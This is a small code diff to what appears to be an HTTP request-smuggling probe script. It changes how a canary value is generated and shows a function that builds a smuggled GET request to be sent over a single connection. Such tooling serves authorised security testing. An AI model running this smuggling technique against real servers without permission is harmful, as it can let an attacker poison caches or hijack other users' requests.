@@ -2,7 +2,7 @@
 fn queue_requests(target, wordlists) {
     if !target.req.contains("Content-Length: ") { throw "smuggle-pause: target.req needs a Content-Length header"; }
     let engine = request_engine(#{ endpoint: target.endpoint, concurrent_connections: 1, requests_per_connection: 100, pipeline: false, max_retries_per_request: 0 });
-    let canary = "wrtz" + randstr(8);
+    let canary = atk_word(12);
     engine.set_state("canary", canary);
     engine.set_state("usable", false);
     let smuggled = "GET /favicon.ico?" + canary + "=1 HTTP/1.1\r\nX: Y";
